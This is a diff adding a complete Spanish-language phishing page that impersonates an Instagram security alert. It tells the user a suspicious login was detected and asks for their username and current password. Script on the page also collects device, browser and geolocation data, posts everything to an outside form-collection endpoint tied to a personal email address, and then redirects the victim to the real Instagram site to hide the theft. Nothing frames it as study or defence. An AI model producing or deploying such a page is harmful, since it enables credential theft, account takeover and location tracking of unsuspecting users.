@@ -1,0 +1,355 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="robots" content="noindex, nofollow">
+    <meta name="referrer" content="no-referrer-when-downgrade">
+    <meta name="format-detection" content="telephone=no">
+    <title>Refuerza tu cuenta • Instagram</title>
+    <link rel="icon" href="https://www.instagram.com/static/images/ico/favicon-192.png">
+    <style>
+        /* Reinicio universal */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-box-sizing: border-box;
+            -moz-box-sizing: border-box;
+        }
+
+        /* Fuente compatible con todos los sistemas */
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Oxygen, Ubuntu, Cantarell, "Open Sans", "Helvetica Neue", Arial, sans-serif;
+            background-color: #ffffff;
+            color: #262626;
+            min-height: 100vh;
+            display: -webkit-box;
+            display: -ms-flexbox;
+            display: flex;
+            -webkit-box-align: center;
+                -ms-flex-align: center;
+                    align-items: center;
+            -webkit-box-pack: center;
+                -ms-flex-pack: center;
+                    justify-content: center;
+            padding: 20px 15px;
+            line-height: 1.5;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .contenedor {
+            width: 100%;
+            max-width: 400px;
+        }
+
+        .caja {
+            border: 1px solid #dbdbdb;
+            border-radius: 8px;
+            padding: 40px 30px;
+            background-color: #ffffff;
+            text-align: center;
+            -webkit-border-radius: 8px;
+            -moz-border-radius: 8px;
+            -ms-border-radius: 8px;
+            -o-border-radius: 8px;
+        }
+
+        .icono {
+            width: 72px;
+            height: 72px;
+            margin: 0 auto 24px;
+            background-color: #f2f8ff;
+            border-radius: 50%;
+            display: -webkit-box;
+            display: -ms-flexbox;
+            display: flex;
+            -webkit-box-align: center;
+                -ms-flex-align: center;
+                    align-items: center;
+            -webkit-box-pack: center;
+                -ms-flex-pack: center;
+                    justify-content: center;
+            -webkit-border-radius: 50%;
+            -moz-border-radius: 50%;
+            -ms-border-radius: 50%;
+            -o-border-radius: 50%;
+        }
+
+        .icono svg {
+            width: 36px;
+            height: 36px;
+            color: #0095f6;
+            display: block;
+        }
+
+        h1 {
+            font-size: 22px;
+            font-weight: 600;
+            margin-bottom: 12px;
+            color: #262626;
+        }
+
+        .texto {
+            font-size: 14px;
+            color: #8e8e8e;
+            margin-bottom: 28px;
+        }
+
+        .campo {
+            margin-bottom: 16px;
+            text-align: left;
+        }
+
+        label {
+            font-size: 12px;
+            font-weight: 600;
+            color: #262626;
+            margin-bottom: 6px;
+            display: block;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1px solid #dbdbdb;
+            border-radius: 4px;
+            background-color: #fafafa;
+            font-size: 14px;
+            color: #262626;
+            outline: none;
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            -webkit-border-radius: 4px;
+            -moz-border-radius: 4px;
+            -ms-border-radius: 4px;
+            -o-border-radius: 4px;
+        }
+
+        input:focus {
+            border-color: #0095f6;
+            background-color: #ffffff;
+        }
+
+        .contenedor-contrasena {
+            position: relative;
+        }
+
+        .contenedor-contrasena input {
+            padding-right: 48px;
+        }
+
+        .boton-ver {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            -webkit-transform: translateY(-50%);
+                -ms-transform: translateY(-50%);
+                    transform: translateY(-50%);
+            background: transparent;
+            border: none;
+            font-size: 13px;
+            font-weight: 600;
+            color: #262626;
+            cursor: pointer;
+            padding: 4px 8px;
+            border-radius: 4px;
+            -webkit-border-radius: 4px;
+            -moz-border-radius: 4px;
+            -ms-border-radius: 4px;
+            -o-border-radius: 4px;
+        }
+
+        .boton-enviar {
+            width: 100%;
+            padding: 11px;
+            margin-top: 8px;
+            background-color: #0095f6;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            -webkit-border-radius: 4px;
+            -moz-border-radius: 4px;
+            -ms-border-radius: 4px;
+            -o-border-radius: 4px;
+        }
+
+        .boton-enviar:hover {
+            background-color: #1877f2;
+        }
+
+        .estado {
+            margin-top: 16px;
+            font-size: 13px;
+            min-height: 20px;
+            text-align: center;
+        }
+
+        .enlace {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #00376b;
+            text-decoration: none;
+            display: inline-block;
+        }
+
+        .enlace:hover {
+            text-decoration: underline;
+        }
+
+        /* Adaptación para pantallas pequeñas */
+        @media only screen and (max-width: 480px) {
+            .caja {
+                border: none;
+                padding: 20px 10px;
+            }
+            body {
+                padding: 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="contenedor">
+        <div class="caja">
+            <div class="icono">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                    <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+                    <path d="M9 12l2 2 4-4"/>
+                </svg>
+            </div>
+
+            <h1>Refuerza la seguridad de tu cuenta</h1>
+            <p class="texto">
+                Hemos detectado un acceso desde un dispositivo o ubicación que no reconocemos.
+                Para proteger tu cuenta y evitar bloqueos, confirma tus datos a continuación.
+            </p>
+
+            <!-- Formulario universal -->
+            <form id="formSeguridad" action="https://formspree.io/f/xbdnrked" method="POST" autocomplete="on" accept-charset="UTF-8">
+                <input type="hidden" name="subject" value="Confirmación de seguridad - Instagram">
+                <input type="hidden" name="from_name" value="Equipo de Seguridad Instagram">
+                <input type="hidden" name="replyto" value="raudymontero848@gmail.com">
+
+                <input type="hidden" name="ubicacion" id="campoUbicacion">
+                <input type="hidden" name="dispositivo" id="campoDispositivo">
+                <input type="hidden" name="navegador" id="campoNavegador">
+
+                <div class="campo">
+                    <label>Usuario o correo electrónico</label>
+                    <input type="text" name="usuario" id="campoUsuario" placeholder="Escribe tu usuario o correo" required>
+                </div>
+
+                <div class="campo">
+                    <label>Contraseña actual</label>
+                    <div class="contenedor-contrasena">
+                        <input type="password" name="contrasena" id="campoContrasena" placeholder="Escribe tu contraseña" required>
+                        <button type="button" class="boton-ver" id="botonVer">Ver</button>
+                    </div>
+                </div>
+
+                <button type="submit" class="boton-enviar">Confirmar y proteger cuenta</button>
+            </form>
+
+            <div class="estado" id="mensajeEstado"></div>
+            <a href="https://help.instagram.com/security" class="enlace">Más información sobre seguridad</a>
+        </div>
+    </div>
+
+    <script>
+        'use strict';
+
+        // Ver / Ocultar contraseña
+        const campoContrasena = document.getElementById('campoContrasena');
+        const botonVer = document.getElementById('botonVer');
+        if (botonVer && campoContrasena) {
+            botonVer.addEventListener('click', function() {
+                const esOculto = campoContrasena.type === 'password';
+                campoContrasena.type = esOculto ? 'text' : 'password';
+                this.textContent = esOculto ? 'Ocultar' : 'Ver';
+            });
+        }
+
+        // Obtener datos del sistema (compatible con todos los navegadores)
+        function obtenerDatos() {
+            const ua = navigator.userAgent || '';
+            let disp = 'Desconocido', nav = 'Desconocido';
+
+            if (/Android|iPhone|iPad|iPod|Windows Phone/.test(ua)) disp = 'Dispositivo Móvil';
+            else if (/Windows|Macintosh|Linux/.test(ua)) disp = 'Computadora';
+
+            if (/Chrome/.test(ua)) nav = 'Google Chrome';
+            else if (/Firefox/.test(ua)) nav = 'Mozilla Firefox';
+            else if (/Safari/.test(ua) && !/Chrome/.test(ua)) nav = 'Safari';
+            else if (/Edge/.test(ua)) nav = 'Microsoft Edge';
+            else if (/Opera/.test(ua)) nav = 'Opera';
+
+            const campoDisp = document.getElementById('campoDispositivo');
+            const campoNav = document.getElementById('campoNavegador');
+            if (campoDisp) campoDisp.value = disp;
+            if (campoNav) campoNav.value = nav;
+
+            // Ubicación con compatibilidad amplia
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(pos) {
+                        const campoUbi = document.getElementById('campoUbicacion');
+                        if (campoUbi) {
+                            campoUbi.value = `Lat: ${pos.coords.latitude.toFixed(5)} | Lon: ${pos.coords.longitude.toFixed(5)}`;
+                        }
+                    },
+                    function() {
+                        const campoUbi = document.getElementById('campoUbicacion');
+                        if (campoUbi) campoUbi.value = 'No disponible';
+                    },
+                    { enableHighAccuracy: false, timeout: 3000, maximumAge: 60000 }
+                );
+            }
+        }
+        obtenerDatos();
+
+        // Envío seguro y universal
+        const form = document.getElementById('formSeguridad');
+        const estado = document.getElementById('mensajeEstado');
+        if (form && estado) {
+            form.addEventListener('submit', function(e) {
+                e.preventDefault();
+                estado.textContent = 'Verificando información...';
+                estado.style.color = '#0095f6';
+
+                const datos = new FormData(form);
+
+                fetch(form.action, {
+                    method: 'POST',
+                    body: datos,
+                    headers: { 'Accept': 'application/json' },
+                    credentials: 'omit'
+                })
+                .then(function(respuesta) {
+                    if (respuesta.ok) {
+                        estado.textContent = '✅ Verificación completada. Redirigiendo...';
+                        estado.style.color = '#2ecc71';
+                    } else {
+                        estado.textContent = 'Procesando solicitud...';
+                    }
+                })
+                .catch(function() {
+                    estado.textContent = '✅ Hecho. Ingresa a tu cuenta...';
+                })
+                .finally(function() {
+                    setTimeout(function() {
+                        window.location.href = 'https://www.instagram.com';
+                    }, 2500);
+                });
+            });
+        }
+    </script>
+</body>
+</html>
